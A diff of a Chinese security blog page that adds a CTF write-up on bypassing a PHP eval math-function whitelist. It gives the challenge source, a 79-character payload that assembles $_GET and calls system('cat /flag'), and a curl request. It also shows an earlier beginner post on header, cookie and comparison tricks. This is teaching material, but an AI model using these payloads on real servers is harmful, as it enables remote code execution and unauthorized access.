@@ -3834,6 +3834,198 @@
     <div class="md-post__meta md-meta">
       <ul class="md-meta__list">
         <li class="md-meta__item">
+          <time datetime="2026-12-09 18:10:00+00:00">2026-12-09</time></li>
+        
+          <li class="md-meta__item">
+            分类于
+            
+              <a href="../php/" class="md-meta__link">PHP</a>, 
+              <a href="../web/" class="md-meta__link">Web</a>, 
+              <a href="./" class="md-meta__link">代码执行</a></li>
+        
+        
+          
+          <li class="md-meta__item">
+            
+              需要 2 分钟阅读时间
+            
+          </li>
+        
+        
+      </ul>
+      
+    </div>
+  </header>
+  <div class="md-post__content md-typeset">
+    <h2 id="eval-79-getshell"><a class="toclink" href="../../math-whitelist-eval-getshell/">数学函数白名单里的 eval：一行 79 字符的 getshell</a></h2>
+<blockquote>
+<p><strong>题目类型</strong>：PHP 代码执行 — 函数白名单 + 禁用引号 + 长度限制</p>
+<p><strong>Flag</strong>：<code>CTF2{cc78979d-e5c0-44dc-8316-f71278d14f8c}</code></p>
+</blockquote>
+<hr />
+<h3 id="_1"><a class="toclink" href="../../math-whitelist-eval-getshell/#_1">题目源码</a></h3>
+<div class="language-php highlight"><pre><span></span><code><span id="__span-52-1"><a id="__codelineno-52-1" name="__codelineno-52-1" href="#__codelineno-52-1"></a><span class="cp">&lt;?php</span>
+</span><span id="__span-52-2"><a id="__codelineno-52-2" name="__codelineno-52-2" href="#__codelineno-52-2"></a><span class="nb">error_reporting</span><span class="p">(</span><span class="mi">0</span><span class="p">);</span>
+</span><span id="__span-52-3"><a id="__codelineno-52-3" name="__codelineno-52-3" href="#__codelineno-52-3"></a><span class="c1">//听说你很喜欢数学，不知道你是否爱它胜过爱flag</span>
+</span><span id="__span-52-4"><a id="__codelineno-52-4" name="__codelineno-52-4" href="#__codelineno-52-4"></a><span class="k">if</span><span class="p">(</span><span class="o">!</span><span class="nb">isset</span><span class="p">(</span><span class="nv">$_GET</span><span class="p">[</span><span class="s1">'c'</span><span class="p">])){</span>
+</span><span id="__span-52-5"><a id="__codelineno-52-5" name="__codelineno-52-5" href="#__codelineno-52-5"></a>    <span class="nb">show_source</span><span class="p">(</span><span class="no">__FILE__</span><span class="p">);</span>
+</span><span id="__span-52-6"><a id="__codelineno-52-6" name="__codelineno-52-6" href="#__codelineno-52-6"></a><span class="p">}</span><span class="k">else</span><span class="p">{</span>
+</span><span id="__span-52-7"><a id="__codelineno-52-7" name="__codelineno-52-7" href="#__codelineno-52-7"></a>    <span class="c1">//例子 c=20-1</span>
+</span><span id="__span-52-8"><a id="__codelineno-52-8" name="__codelineno-52-8" href="#__codelineno-52-8"></a>    <span class="nv">$content</span> <span class="o">=</span> <span class="nv">$_GET</span><span class="p">[</span><span class="s1">'c'</span><span class="p">];</span>
+</span><span id="__span-52-9"><a id="__codelineno-52-9" name="__codelineno-52-9" href="#__codelineno-52-9"></a>    <span class="k">if</span> <span class="p">(</span><span class="nb">strlen</span><span class="p">(</span><span class="nv">$content</span><span class="p">)</span> <span class="o">&gt;=</span> <span class="mi">80</span><span class="p">)</span> <span class="p">{</span>
+</span><span id="__span-52-10"><a id="__codelineno-52-10" name="__codelineno-52-10" href="#__codelineno-52-10"></a>        <span class="k">die</span><span class="p">(</span><span class="s2">"太长了不会算"</span><span class="p">);</span>
+</span><span id="__span-52-11"><a id="__codelineno-52-11" name="__codelineno-52-11" href="#__codelineno-52-11"></a>    <span class="p">}</span>
+</span><span id="__span-52-12"><a id="__codelineno-52-12" name="__codelineno-52-12" href="#__codelineno-52-12"></a>    <span class="nv">$blacklist</span> <span class="o">=</span> <span class="p">[</span><span class="s1">' '</span><span class="p">,</span> <span class="s1">'\t'</span><span class="p">,</span> <span class="s1">'\r'</span><span class="p">,</span> <span class="s1">'\n'</span><span class="p">,</span><span class="s1">'\''</span><span class="p">,</span> <span class="s1">'"'</span><span class="p">,</span> <span class="s1">'`'</span><span class="p">,</span> <span class="s1">'\['</span><span class="p">,</span> <span class="s1">'\]'</span><span class="p">];</span>
+</span><span id="__span-52-13"><a id="__codelineno-52-13" name="__codelineno-52-13" href="#__codelineno-52-13"></a>    <span class="k">foreach</span> <span class="p">(</span><span class="nv">$blacklist</span> <span class="k">as</span> <span class="nv">$blackitem</span><span class="p">)</span> <span class="p">{</span>
+</span><span id="__span-52-14"><a id="__codelineno-52-14" name="__codelineno-52-14" href="#__codelineno-52-14"></a>        <span class="k">if</span> <span class="p">(</span><span class="nb">preg_match</span><span class="p">(</span><span class="s1">'/'</span> <span class="o">.</span> <span class="nv">$blackitem</span> <span class="o">.</span> <span class="s1">'/m'</span><span class="p">,</span> <span class="nv">$content</span><span class="p">))</span> <span class="p">{</span>
+</span><span id="__span-52-15"><a id="__codelineno-52-15" name="__codelineno-52-15" href="#__codelineno-52-15"></a>            <span class="k">die</span><span class="p">(</span><span class="s2">"请不要输入奇奇怪怪的字符"</span><span class="p">);</span>
+</span><span id="__span-52-16"><a id="__codelineno-52-16" name="__codelineno-52-16" href="#__codelineno-52-16"></a>        <span class="p">}</span>
+</span><span id="__span-52-17"><a id="__codelineno-52-17" name="__codelineno-52-17" href="#__codelineno-52-17"></a>    <span class="p">}</span>
+</span><span id="__span-52-18"><a id="__codelineno-52-18" name="__codelineno-52-18" href="#__codelineno-52-18"></a>    <span class="c1">//常用数学函数http://www.w3school.com.cn/php/php_ref_math.asp</span>
+</span><span id="__span-52-19"><a id="__codelineno-52-19" name="__codelineno-52-19" href="#__codelineno-52-19"></a>    <span class="nv">$whitelist</span> <span class="o">=</span> <span class="p">[</span><span class="s1">'abs'</span><span class="p">,</span><span class="s1">'acos'</span><span class="p">,</span><span class="o">...</span> <span class="s1">'sin'</span><span class="p">,</span><span class="s1">'sinh'</span><span class="p">,</span><span class="s1">'sqrt'</span><span class="p">,</span><span class="s1">'srand'</span><span class="p">,</span><span class="s1">'tan'</span><span class="p">,</span><span class="s1">'tanh'</span><span class="p">];</span>
+</span><span id="__span-52-20"><a id="__codelineno-52-20" name="__codelineno-52-20" href="#__codelineno-52-20"></a>    <span class="nb">preg_match_all</span><span class="p">(</span><span class="s1">'/[a-zA-Z_\x7f-\xff][a-zA-Z_0-9\x7f-\xff]*/'</span><span class="p">,</span> <span class="nv">$content</span><span class="p">,</span> <span class="nv">$used_funcs</span><span class="p">);</span>
+</span><span id="__span-52-21"><a id="__codelineno-52-21" name="__codelineno-52-21" href="#__codelineno-52-21"></a>    <span class="k">foreach</span> <span class="p">(</span><span class="nv">$used_funcs</span><span class="p">[</span><span class="mi">0</span><span class="p">]</span> <span class="k">as</span> <span class="nv">$func</span><span class="p">)</span> <span class="p">{</span>
+</span><span id="__span-52-22"><a id="__codelineno-52-22" name="__codelineno-52-22" href="#__codelineno-52-22"></a>        <span class="k">if</span> <span class="p">(</span><span class="o">!</span><span class="nb">in_array</span><span class="p">(</span><span class="nv">$func</span><span class="p">,</span> <span class="nv">$whitelist</span><span class="p">))</span> <span class="p">{</span>
+</span><span id="__span-52-23"><a id="__codelineno-52-23" name="__codelineno-52-23" href="#__codelineno-52-23"></a>            <span class="k">die</span><span class="p">(</span><span class="s2">"请不要输入奇奇怪怪的函数"</span><span class="p">);</span>
+</span><span id="__span-52-24"><a id="__codelineno-52-24" name="__codelineno-52-24" href="#__codelineno-52-24"></a>        <span class="p">}</span>
+</span><span id="__span-52-25"><a id="__codelineno-52-25" name="__codelineno-52-25" href="#__codelineno-52-25"></a>    <span class="p">}</span>
+</span><span id="__span-52-26"><a id="__codelineno-52-26" name="__codelineno-52-26" href="#__codelineno-52-26"></a>    <span class="c1">//帮你算出答案</span>
+</span><span id="__span-52-27"><a id="__codelineno-52-27" name="__codelineno-52-27" href="#__codelineno-52-27"></a>    <span class="k">eval</span><span class="p">(</span><span class="s1">'echo '</span><span class="o">.</span><span class="nv">$content</span><span class="o">.</span><span class="s1">';'</span><span class="p">);</span>
+</span><span id="__span-52-28"><a id="__codelineno-52-28" name="__codelineno-52-28" href="#__codelineno-52-28"></a><span class="p">}</span>
+</span></code></pre></div>
+<hr />
+<h3 id="_2"><a class="toclink" href="../../math-whitelist-eval-getshell/#_2">四个限制，卡死了常规思路</a></h3>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-53-1"><a id="__codelineno-53-1" name="__codelineno-53-1" href="#__codelineno-53-1"></a>① 长度 &lt; 80
+</span><span id="__span-53-2"><a id="__codelineno-53-2" name="__codelineno-53-2" href="#__codelineno-53-2"></a>② 不能有空格、引号、反引号、方括号
+</span><span id="__span-53-3"><a id="__codelineno-53-3" name="__codelineno-53-3" href="#__codelineno-53-3"></a>③ 出现的每个"单词"必须在上面的数学函数白名单里
+</span><span id="__span-53-4"><a id="__codelineno-53-4" name="__codelineno-53-4" href="#__codelineno-53-4"></a>④ 最后会 eval('echo ' . $content . ';')
+</span></code></pre></div>
+<p><strong>矛盾很明确：</strong></p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-54-1"><a id="__codelineno-54-1" name="__codelineno-54-1" href="#__codelineno-54-1"></a>想执行命令 → 要写 system
+</span><span id="__span-54-2"><a id="__codelineno-54-2" name="__codelineno-54-2" href="#__codelineno-54-2"></a>但 system 不在白名单 → 被 ③ 拦
+</span><span id="__span-54-3"><a id="__codelineno-54-3" name="__codelineno-54-3" href="#__codelineno-54-3"></a>想用引号写 "system" 字符串 → 被 ② 拦
+</span></code></pre></div>
+<p><strong>唯一的出路是：用白名单里的函数，把 <code>system</code> 这个名字</strong>拼<strong>出来。</strong></p>
+<hr />
+<h3 id="_get"><a class="toclink" href="../../math-whitelist-eval-getshell/#_get">解法：用数学函数拼出 "_GET"</a></h3>
+<h4 id="payload"><a class="toclink" href="../../math-whitelist-eval-getshell/#payload">Payload</a></h4>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-55-1"><a id="__codelineno-55-1" name="__codelineno-55-1" href="#__codelineno-55-1"></a>?c=$pi=base_convert(37907361743,10,36)(dechex(1598506324));($$pi){pi}(($$pi){abs})&amp;pi=system&amp;abs=cat /flag
+</span></code></pre></div>
+<h4 id="_3"><a class="toclink" href="../../math-whitelist-eval-getshell/#_3">拆开看每一步</a></h4>
+<p><strong>① <code>base_convert(37907361743,10,36)</code> → <code>"hex2bin"</code></strong></p>
+<p><strong><code>base_convert</code> 能把十进制转成 36 进制，而 36 进制用的字符集正好是 <code>0-9a-z</code>——也就是小写字母。</strong></p>
+<p><strong>所以任何一个纯小写字母的函数名，都能用 <code>base_convert(十进制数, 10, 36)</code> 拼出来。</strong></p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-56-1"><a id="__codelineno-56-1" name="__codelineno-56-1" href="#__codelineno-56-1"></a>37907361743 转成 36 进制 = hex2bin
+</span></code></pre></div>
+<p><strong><code>hex2bin</code> 不在白名单里，但它现在只是一个</strong>字符串<strong>，不是被调用的函数名，所以 ③ 检查不到它。</strong></p>
+<p><strong>② <code>dechex(1598506324)</code> → <code>"5f474554"</code></strong></p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-57-1"><a id="__codelineno-57-1" name="__codelineno-57-1" href="#__codelineno-57-1"></a>1598506324 的十六进制 = 5f474554
+</span><span id="__span-57-2"><a id="__codelineno-57-2" name="__codelineno-57-2" href="#__codelineno-57-2"></a>5f 47 45 54            = _  G  E  T
+</span></code></pre></div>
+<p><strong>③ <code>hex2bin("5f474554")</code> → <code>"_GET"</code></strong></p>
+<p><strong>于是 <code>$pi = "_GET"</code>。</strong></p>
+<p><strong>为什么变量名叫 <code>$pi</code>？因为 <code>pi</code> 在白名单里，<code>$pi</code> 提取出来的标识符就是 <code>pi</code>，能通过 ③。</strong></p>
+<p><strong>④ <code>($$pi){pi}</code> → <code>$_GET{pi}</code> → <code>$_GET['pi']</code></strong></p>
+<ul>
+<li><code>$$pi</code> 是可变变量：<code>$pi</code> 的值是 <code>"_GET"</code>，所以 <code>$$pi</code> 就是 <code>$_GET</code></li>
+<li><code>{pi}</code> 用<strong>花括号</strong>代替方括号——<strong>因为方括号被黑名单拦了，花括号没拦</strong></li>
+<li>数组用 <code>{'pi'}</code> 取值，等价于 <code>['pi']</code></li>
+</ul>
+<p><strong>⑤ <code>(($$pi){abs})</code> → <code>$_GET['abs']</code></strong></p>
+<p><strong>abs 也在白名单里，同理。</strong></p>
+<p><strong>⑥ 最终 eval 展开</strong></p>
+<div class="language-php highlight"><pre><span></span><code><span id="__span-58-1"><a id="__codelineno-58-1" name="__codelineno-58-1" href="#__codelineno-58-1"></a><span class="x">echo $_GET['pi']($_GET['abs']);</span>
+</span></code></pre></div>
+<p><strong>代入参数后就是：</strong></p>
+<div class="language-php highlight"><pre><span></span><code><span id="__span-59-1"><a id="__codelineno-59-1" name="__codelineno-59-1" href="#__codelineno-59-1"></a><span class="x">echo system('cat /flag');</span>
+</span></code></pre></div>
+<hr />
+<h3 id="_4"><a class="toclink" href="../../math-whitelist-eval-getshell/#_4">为什么每个标识符都能过白名单</a></h3>
+<p><strong><code>preg_match_all</code> 抓出来的"单词"只有这些：</strong></p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-60-1"><a id="__codelineno-60-1" name="__codelineno-60-1" href="#__codelineno-60-1"></a>pi
+</span><span id="__span-60-2"><a id="__codelineno-60-2" name="__codelineno-60-2" href="#__codelineno-60-2"></a>base_convert
+</span><span id="__span-60-3"><a id="__codelineno-60-3" name="__codelineno-60-3" href="#__codelineno-60-3"></a>dechex
+</span><span id="__span-60-4"><a id="__codelineno-60-4" name="__codelineno-60-4" href="#__codelineno-60-4"></a>pi
+</span><span id="__span-60-5"><a id="__codelineno-60-5" name="__codelineno-60-5" href="#__codelineno-60-5"></a>abs
+</span></code></pre></div>
+<p><strong>全部在白名单里。</strong><code>hex2bin</code> 和 <code>_GET</code> 都是<strong>运行时才拼出来的字符串</strong>，源码里根本没出现这两个词。</p>
+<p><strong>这就是这题的核心思想：白名单检查的是</strong>源码文本<strong>，而代码执行发生在</strong>运行时<strong>——两者之间有缝。</strong></p>
+<hr />
+<h3 id="_5"><a class="toclink" href="../../math-whitelist-eval-getshell/#_5">长度正好卡在线上</a></h3>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-61-1"><a id="__codelineno-61-1" name="__codelineno-61-1" href="#__codelineno-61-1"></a>$pi=base_convert(37907361743,10,36)(dechex(1598506324));($$pi){pi}(($$pi){abs})
+</span></code></pre></div>
+<p><strong>79 个字符，限制是 <code>&lt; 80</code>。差了 1 个字符就过不去。</strong></p>
+<p><strong>这也是这类题的特点：payload 不是随便写的，是抠出来的。</strong></p>
+<hr />
+<table>
+<thead>
+<tr>
+<th>限制</th>
+<th>绕过手段</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>禁用引号</td>
+<td>用 <code>hex2bin</code> + <code>dechex</code> 拼字符串</td>
+</tr>
+<tr>
+<td>函数白名单</td>
+<td>用 <code>base_convert(...,10,36)</code> 拼出不在名单里的函数名</td>
+</tr>
+<tr>
+<td>禁用方括号</td>
+<td>用 <code>{key}</code> 花括号取数组元素</td>
+</tr>
+<tr>
+<td>长度 &lt; 80</td>
+<td>变量名用最短的 <code>$pi</code>，不写多余空格</td>
+</tr>
+<tr>
+<td>标识符检查</td>
+<td>只出现白名单函数名，其余全是运行时字符串</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<details class="note">
+<summary>完整请求</summary>
+<div class="language-bash highlight"><pre><span></span><code><span id="__span-62-1"><a id="__codelineno-62-1" name="__codelineno-62-1" href="#__codelineno-62-1"></a>curl<span class="w"> </span>-s<span class="w"> </span>-G<span class="w"> </span><span class="s2">"http://目标/"</span><span class="w"> </span><span class="se">\</span>
+</span><span id="__span-62-2"><a id="__codelineno-62-2" name="__codelineno-62-2" href="#__codelineno-62-2"></a><span class="w">  </span>--data-urlencode<span class="w"> </span><span class="s1">'c=$pi=base_convert(37907361743,10,36)(dechex(1598506324));($$pi){pi}(($$pi){abs})'</span><span class="w"> </span><span class="se">\</span>
+</span><span id="__span-62-3"><a id="__codelineno-62-3" name="__codelineno-62-3" href="#__codelineno-62-3"></a><span class="w">  </span>--data-urlencode<span class="w"> </span><span class="s1">'pi=system'</span><span class="w"> </span><span class="se">\</span>
+</span><span id="__span-62-4"><a id="__codelineno-62-4" name="__codelineno-62-4" href="#__codelineno-62-4"></a><span class="w">  </span>--data-urlencode<span class="w"> </span><span class="s1">'abs=cat /flag'</span>
+</span></code></pre></div>
+<p><strong>输出开头会多一个 <code>_GET</code>，那是 <code>eval</code> 里 <code>echo</code> 把赋值结果也打出来了，不影响。</strong></p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-63-1"><a id="__codelineno-63-1" name="__codelineno-63-1" href="#__codelineno-63-1"></a>_GETCTF2{cc78979d-e5c0-44dc-8316-f71278d14f8c}
+</span></code></pre></div>
+</details>
+<details class="note">
+<summary>这题踩的坑</summary>
+<p><strong>① <code>1598506324</code> 是 <code>_GET</code> 不是 <code>_POST</code></strong></p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-64-1"><a id="__codelineno-64-1" name="__codelineno-64-1" href="#__codelineno-64-1"></a>_GET  → 0x5f474554 → 1598506324
+</span><span id="__span-64-2"><a id="__codelineno-64-2" name="__codelineno-64-2" href="#__codelineno-64-2"></a>_POST → 0x5f504f5354 → 409369269076
+</span></code></pre></div>
+<p><strong>换一种超全局变量，数字要跟着换。</strong>用错的话 <code>hex2bin</code> 出来是别的键名，整条链就断。</p>
+<p><strong>② 忘了方括号也被禁</strong></p>
+<p><strong><code>$_GET['pi']</code> 写不出来——<code>[</code> <code>]</code> 在黑名单里。</strong>必须用 <code>{pi}</code>。</p>
+<p><strong>③ 以为 <code>hex2bin</code> 能直接写</strong></p>
+<p><strong>它不在白名单里，写出来就 <code>die</code>。</strong>必须用 <code>base_convert</code> 拼。</p>
+<p><strong>④ 变量名随便起</strong></p>
+<p><strong><code>$a</code>、<code>$x</code> 都不行——<code>a</code>、<code>x</code> 不在白名单。</strong><code>pi</code>、<code>abs</code>、<code>sin</code> 这些才是"合法变量名"。</p>
+<p><strong>⑤ 长度超了</strong></p>
+<p><strong>79 是很紧的余量，多一个分号、多一个空格就 <code>太长了不会算</code>。</strong></p>
+</details>
+    
+    
+  </div>
+</article>
+      
+        <article class="md-post md-post--excerpt">
+  <header class="md-post__header">
+    
+    <div class="md-post__meta md-meta">
+      <ul class="md-meta__list">
+        <li class="md-meta__item">
           <time datetime="2026-10-24 00:00:00+00:00">2026-10-24</time></li>
         
           <li class="md-meta__item">
@@ -3956,90 +4148,90 @@
 <p>第一题米米的奇幻之旅，一共六关，都是很基础的东西。</p>
 <p><img alt="第一关" src="../../../assets/images/mimi-adventure/01-level1.png" /></p>
 <h3 id="_2"><a class="toclink" href="../../mimi-adventure/#_2">第一关 · 数字=字符串的魔法</a></h3>
-<div class="language-php highlight"><pre><span></span><code><span id="__span-16-1"><a id="__codelineno-16-1" name="__codelineno-16-1" href="#__codelineno-16-1"></a><span class="x">if($_GET['step1']=='2026'){</span>
-</span><span id="__span-16-2"><a id="__codelineno-16-2" name="__codelineno-16-2" href="#__codelineno-16-2"></a><span class="x">    echo '第一关通过！';</span>
-</span><span id="__span-16-3"><a id="__codelineno-16-3" name="__codelineno-16-3" href="#__codelineno-16-3"></a><span class="x">}</span>
+<div class="language-php highlight"><pre><span></span><code><span id="__span-0-1"><a id="__codelineno-0-1" name="__codelineno-0-1" href="#__codelineno-0-1"></a><span class="x">if($_GET['step1']=='2026'){</span>
+</span><span id="__span-0-2"><a id="__codelineno-0-2" name="__codelineno-0-2" href="#__codelineno-0-2"></a><span class="x">    echo '第一关通过！';</span>
+</span><span id="__span-0-3"><a id="__codelineno-0-3" name="__codelineno-0-3" href="#__codelineno-0-3"></a><span class="x">}</span>
 </span></code></pre></div>
 <p>首先是一个 PHP 弱比较，直接构造 payload：</p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-17-1"><a id="__codelineno-17-1" name="__codelineno-17-1" href="#__codelineno-17-1"></a>/?step1=2026
+<div class="language-text highlight"><pre><span></span><code><span id="__span-1-1"><a id="__codelineno-1-1" name="__codelineno-1-1" href="#__codelineno-1-1"></a>/?step1=2026
 </span></code></pre></div>
 <p><strong>过。</strong></p>
 <h3 id="_3"><a class="toclink" href="../../mimi-adventure/#_3">第二关 · 穿越消失的文字</a></h3>
 <p><img alt="第二关" src="../../../assets/images/mimi-adventure/02-level2.png" /></p>
-<div class="language-php highlight"><pre><span></span><code><span id="__span-18-1"><a id="__codelineno-18-1" name="__codelineno-18-1" href="#__codelineno-18-1"></a><span class="x">$key=$_GET['step2'];</span>
-</span><span id="__span-18-2"><a id="__codelineno-18-2" name="__codelineno-18-2" href="#__codelineno-18-2"></a><span class="x">$key=str_replace('flag', '', $key);</span>
-</span><span id="__span-18-3"><a id="__codelineno-18-3" name="__codelineno-18-3" href="#__codelineno-18-3"></a><span class="x">if($key==='flag'){</span>
-</span><span id="__span-18-4"><a id="__codelineno-18-4" name="__codelineno-18-4" href="#__codelineno-18-4"></a><span class="x">    success;</span>
-</span><span id="__span-18-5"><a id="__codelineno-18-5" name="__codelineno-18-5" href="#__codelineno-18-5"></a><span class="x">}</span>
+<div class="language-php highlight"><pre><span></span><code><span id="__span-2-1"><a id="__codelineno-2-1" name="__codelineno-2-1" href="#__codelineno-2-1"></a><span class="x">$key=$_GET['step2'];</span>
+</span><span id="__span-2-2"><a id="__codelineno-2-2" name="__codelineno-2-2" href="#__codelineno-2-2"></a><span class="x">$key=str_replace('flag', '', $key);</span>
+</span><span id="__span-2-3"><a id="__codelineno-2-3" name="__codelineno-2-3" href="#__codelineno-2-3"></a><span class="x">if($key==='flag'){</span>
+</span><span id="__span-2-4"><a id="__codelineno-2-4" name="__codelineno-2-4" href="#__codelineno-2-4"></a><span class="x">    success;</span>
+</span><span id="__span-2-5"><a id="__codelineno-2-5" name="__codelineno-2-5" href="#__codelineno-2-5"></a><span class="x">}</span>
 </span></code></pre></div>
 <p>这关会把 <code>flag</code> 字符替换为空，注意<strong>替换之后拼起来还是 <code>flag</code></strong>，所以双写绕过：</p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-19-1"><a id="__codelineno-19-1" name="__codelineno-19-1" href="#__codelineno-19-1"></a>/?step1=2026&amp;step2=fflaglag
+<div class="language-text highlight"><pre><span></span><code><span id="__span-3-1"><a id="__codelineno-3-1" name="__codelineno-3-1" href="#__codelineno-3-1"></a>/?step1=2026&amp;step2=fflaglag
 </span></code></pre></div>
 <div class="admonition warning">
 <p class="admonition-title">纠正一个常见误解</p>
 <p><code>str_replace('flag','',$key)</code> 默认替换<strong>所有</strong>匹配，不是只替换一次。</p>
 <p>双写之所以有效，是因为 <code>fflaglag</code> 里只有<strong>一个</strong> <code>flag</code> 子串（不重叠）：</p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-20-1"><a id="__codelineno-20-1" name="__codelineno-20-1" href="#__codelineno-20-1"></a>f f l a g l a g
-</span><span id="__span-20-2"><a id="__codelineno-20-2" name="__codelineno-20-2" href="#__codelineno-20-2"></a>  └─flag─┘              ← 只有这一处
-</span><span id="__span-20-3"><a id="__codelineno-20-3" name="__codelineno-20-3" href="#__codelineno-20-3"></a>删掉后 → f + lag = fla g → 又拼回 "flag"
+<div class="language-text highlight"><pre><span></span><code><span id="__span-4-1"><a id="__codelineno-4-1" name="__codelineno-4-1" href="#__codelineno-4-1"></a>f f l a g l a g
+</span><span id="__span-4-2"><a id="__codelineno-4-2" name="__codelineno-4-2" href="#__codelineno-4-2"></a>  └─flag─┘              ← 只有这一处
+</span><span id="__span-4-3"><a id="__codelineno-4-3" name="__codelineno-4-3" href="#__codelineno-4-3"></a>删掉后 → f + lag = fla g → 又拼回 "flag"
 </span></code></pre></div>
 <p>实测：</p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-21-1"><a id="__codelineno-21-1" name="__codelineno-21-1" href="#__codelineno-21-1"></a>原串: fflaglag
-</span><span id="__span-21-2"><a id="__codelineno-21-2" name="__codelineno-21-2" href="#__codelineno-21-2"></a>删掉 'flag' 后: [flag]
-</span><span id="__span-21-3"><a id="__codelineno-21-3" name="__codelineno-21-3" href="#__codelineno-21-3"></a>含 'flag' 出现次数 = 1
+<div class="language-text highlight"><pre><span></span><code><span id="__span-5-1"><a id="__codelineno-5-1" name="__codelineno-5-1" href="#__codelineno-5-1"></a>原串: fflaglag
+</span><span id="__span-5-2"><a id="__codelineno-5-2" name="__codelineno-5-2" href="#__codelineno-5-2"></a>删掉 'flag' 后: [flag]
+</span><span id="__span-5-3"><a id="__codelineno-5-3" name="__codelineno-5-3" href="#__codelineno-5-3"></a>含 'flag' 出现次数 = 1
 </span></code></pre></div>
 </div>
 <h3 id="_4"><a class="toclink" href="../../mimi-adventure/#_4">第三关 · 来自本机的访客</a></h3>
 <p><img alt="第三关" src="../../../assets/images/mimi-adventure/03-level3.png" /></p>
 <p>提示伪造地址，在 Burp Suite 抓包后在请求头里加上一行：</p>
-<div class="language-http highlight"><pre><span></span><code><span id="__span-22-1"><a id="__codelineno-22-1" name="__codelineno-22-1" href="#__codelineno-22-1"></a><span class="err">X-Forwarded-For: 127.0.0.1</span>
+<div class="language-http highlight"><pre><span></span><code><span id="__span-6-1"><a id="__codelineno-6-1" name="__codelineno-6-1" href="#__codelineno-6-1"></a><span class="err">X-Forwarded-For: 127.0.0.1</span>
 </span></code></pre></div>
 <p><strong>过。</strong></p>
 <h3 id="_5"><a class="toclink" href="../../mimi-adventure/#_5">第四关 · 管理员身份卡</a></h3>
 <p><img alt="第四关" src="../../../assets/images/mimi-adventure/04-level4.png" /></p>
-<div class="language-php highlight"><pre><span></span><code><span id="__span-23-1"><a id="__codelineno-23-1" name="__codelineno-23-1" href="#__codelineno-23-1"></a><span class="x">if($_COOKIE['admin']=='1'){</span>
-</span><span id="__span-23-2"><a id="__codelineno-23-2" name="__codelineno-23-2" href="#__codelineno-23-2"></a><span class="x">    success;</span>
-</span><span id="__span-23-3"><a id="__codelineno-23-3" name="__codelineno-23-3" href="#__codelineno-23-3"></a><span class="x">}</span>
+<div class="language-php highlight"><pre><span></span><code><span id="__span-7-1"><a id="__codelineno-7-1" name="__codelineno-7-1" href="#__codelineno-7-1"></a><span class="x">if($_COOKIE['admin']=='1'){</span>
+</span><span id="__span-7-2"><a id="__codelineno-7-2" name="__codelineno-7-2" href="#__codelineno-7-2"></a><span class="x">    success;</span>
+</span><span id="__span-7-3"><a id="__codelineno-7-3" name="__codelineno-7-3" href="#__codelineno-7-3"></a><span class="x">}</span>
 </span></code></pre></div>
 <p>Cookie 就是浏览器用来判断用户身份的，所以直接把 cookie 里的全删了，改为：</p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-24-1"><a id="__codelineno-24-1" name="__codelineno-24-1" href="#__codelineno-24-1"></a>admin=1
+<div class="language-text highlight"><pre><span></span><code><span id="__span-8-1"><a id="__codelineno-8-1" name="__codelineno-8-1" href="#__codelineno-8-1"></a>admin=1
 </span></code></pre></div>
 <p><strong>过。</strong></p>
 <h3 id="_6"><a class="toclink" href="../../mimi-adventure/#_6">第五关 · 来自东方的语言</a></h3>
 <p><img alt="第五关" src="../../../assets/images/mimi-adventure/05-level5.png" /></p>
 <p>这关说只接待来自喵星的访客，要「语言标记」。</p>
 <p><code>zh-CN</code> 在 <code>Accept-Language</code> 里面已经有了，所以直接把 <code>miao</code> 添加在后面：</p>
-<div class="language-http highlight"><pre><span></span><code><span id="__span-25-1"><a id="__codelineno-25-1" name="__codelineno-25-1" href="#__codelineno-25-1"></a><span class="err">Accept-Language: zh-CN,zh;q=0.9,...,miao</span>
+<div class="language-http highlight"><pre><span></span><code><span id="__span-9-1"><a id="__codelineno-9-1" name="__codelineno-9-1" href="#__codelineno-9-1"></a><span class="err">Accept-Language: zh-CN,zh;q=0.9,...,miao</span>
 </span></code></pre></div>
 <p><strong>过。</strong></p>
 <h3 id="boss"><a class="toclink" href="../../mimi-adventure/#boss">第六关 · 最终 Boss 喵</a></h3>
 <p><img alt="第六关" src="../../../assets/images/mimi-adventure/06-level6.png" /></p>
-<div class="language-php highlight"><pre><span></span><code><span id="__span-26-1"><a id="__codelineno-26-1" name="__codelineno-26-1" href="#__codelineno-26-1"></a><span class="x">$pwd=$_GET["pwd"];</span>
-</span><span id="__span-26-2"><a id="__codelineno-26-2" name="__codelineno-26-2" href="#__codelineno-26-2"></a><span class="x">if($pwd==0 &amp;&amp; strlen($pwd)&gt;0){</span>
-</span><span id="__span-26-3"><a id="__codelineno-26-3" name="__codelineno-26-3" href="#__codelineno-26-3"></a><span class="x">    flag</span>
-</span><span id="__span-26-4"><a id="__codelineno-26-4" name="__codelineno-26-4" href="#__codelineno-26-4"></a><span class="x">}</span>
+<div class="language-php highlight"><pre><span></span><code><span id="__span-10-1"><a id="__codelineno-10-1" name="__codelineno-10-1" href="#__codelineno-10-1"></a><span class="x">$pwd=$_GET["pwd"];</span>
+</span><span id="__span-10-2"><a id="__codelineno-10-2" name="__codelineno-10-2" href="#__codelineno-10-2"></a><span class="x">if($pwd==0 &amp;&amp; strlen($pwd)&gt;0){</span>
+</span><span id="__span-10-3"><a id="__codelineno-10-3" name="__codelineno-10-3" href="#__codelineno-10-3"></a><span class="x">    flag</span>
+</span><span id="__span-10-4"><a id="__codelineno-10-4" name="__codelineno-10-4" href="#__codelineno-10-4"></a><span class="x">}</span>
 </span></code></pre></div>
 <p>说要既满足等于 0 又要长度大于 0，那不就是 <code>0</code> 吗：</p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-27-1"><a id="__codelineno-27-1" name="__codelineno-27-1" href="#__codelineno-27-1"></a>/?step1=2026&amp;step2=fflaglag&amp;pwd=0
